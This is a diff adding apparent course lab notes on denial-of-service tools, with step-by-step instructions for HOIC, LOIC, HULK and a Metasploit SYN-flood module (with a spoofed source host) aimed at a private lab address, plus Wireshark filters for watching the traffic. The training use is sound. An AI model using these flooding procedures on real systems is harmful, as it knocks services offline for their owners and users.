@@ -1,0 +1,44 @@
+6_b_ddos_tools
+
+HOIC
+1. Run HOIC as Administrator.
+2. Set Threads to 2.
+3. Click + Add Target.
+4. Enter the lab URL.
+5. Set Power to Low.
+6. Click Fire.
+7. Watch the Requests counter.
+8. Click Stop after a few seconds.
+9. Check the target's CPU, bandwidth, and response time.
+
+LOIC
+1. Run LOIC as Administrator.
+2. Enter the lab URL or IP.
+3. Click Lock On.
+4. Select TCP, UDP, or HTTP.
+5. Set a low thread count.
+6. Click IMMA CHARGIN MAH LAZER.
+7. Observe the attack counters.
+8. Click the button again to stop.
+
+HULK
+1. Download HULK or a Python 3 port such as ihulk.py.
+2. Open a terminal in the script folder.
+3. python3 hulk.py --help
+4. python3 hulk.py http://10.10.50.211/
+5. In Wireshark, filter http.request.
+6. Stop with Ctrl+C.
+
+Metasploit
+1. sudo msfconsole
+2. use auxiliary/dos/tcp/synflood
+3. show options
+4. set RHOSTS 10.10.50.211
+5. set RPORT 80
+6. set SRCHOST 10.10.50.200
+7. set SPORT 12345
+8. exploit
+9. In Wireshark, filter tcp.flags.syn == 1
+10. Stop with Ctrl+C.
+
+Use only a lab server that you own.
